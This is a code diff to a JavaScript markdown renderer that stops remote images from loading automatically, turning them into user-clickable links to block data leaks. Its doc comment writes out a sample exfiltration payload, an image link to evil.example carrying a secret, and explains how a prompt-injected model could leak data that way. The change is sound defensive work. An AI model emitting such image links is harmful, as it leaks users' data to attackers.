@@ -12,12 +12,26 @@ function safeUrl(u) {
   return /^(https?:|mailto:)/i.test(url) || /^data:image\//i.test(url) ? escapeHtml(url) : "#";
 }
 
+/**
+ * Images from the web are NOT loaded automatically: a prompt-injected model could otherwise leak
+ * data just by writing ![](https://evil.example/?d=<secret>) — the browser would fetch it at once.
+ * They become a link the user can choose to open; inline data: images still show.
+ */
+function image(alt, u) {
+  const url = u.replace(/&amp;/g, "&").trim();
+  if (/^data:image\/(png|jpe?g|gif|webp);/i.test(url)) return `<img alt="${alt}" src="${escapeHtml(url)}" style="max-width:100%">`;
+  if (!/^https?:/i.test(url)) return alt;
+  let host = "";
+  try { host = new URL(url).hostname; } catch {}
+  return `<a class="ext-img" href="${escapeHtml(url)}" target="_blank" rel="noopener noreferrer" title="Ảnh ngoài — không tự tải để bảo vệ dữ liệu">🖼 ${alt || "Ảnh"} <small>(${escapeHtml(host)})</small></a>`;
+}
+
 function inline(text) {
   // text is already HTML-escaped; code spans and math were swapped for placeholders earlier
   return text
-    .replace(/!\[([^\]]*)\]\(([^)\s]+)\)/g, (_, alt, u) => `<img alt="${alt}" src="${safeUrl(u)}" style="max-width:100%">`)
-    .replace(/\[([^\]]+)\]\(([^)\s]+)\)/g, (_, t, u) => `<a href="${safeUrl(u)}" target="_blank" rel="noopener">${t}</a>`)
-    .replace(/(^|[\s(])(https?:\/\/[^\s<)]+)/g, (_, p, u) => `${p}<a href="${safeUrl(u)}" target="_blank" rel="noopener">${u}</a>`)
+    .replace(/!\[([^\]]*)\]\(([^)\s]+)\)/g, (_, alt, u) => image(alt, u))
+    .replace(/\[([^\]]+)\]\(([^)\s]+)\)/g, (_, t, u) => `<a href="${safeUrl(u)}" target="_blank" rel="noopener noreferrer">${t}</a>`)
+    .replace(/(^|[\s(])(https?:\/\/[^\s<)]+)/g, (_, p, u) => `${p}<a href="${safeUrl(u)}" target="_blank" rel="noopener noreferrer">${u}</a>`)
     .replace(/\*\*([^*]+)\*\*/g, "<strong>$1</strong>")
     .replace(/__([^_]+)__/g, "<strong>$1</strong>")
     .replace(/(^|[^*])\*([^*\n]+)\*/g, "$1<em>$2</em>")
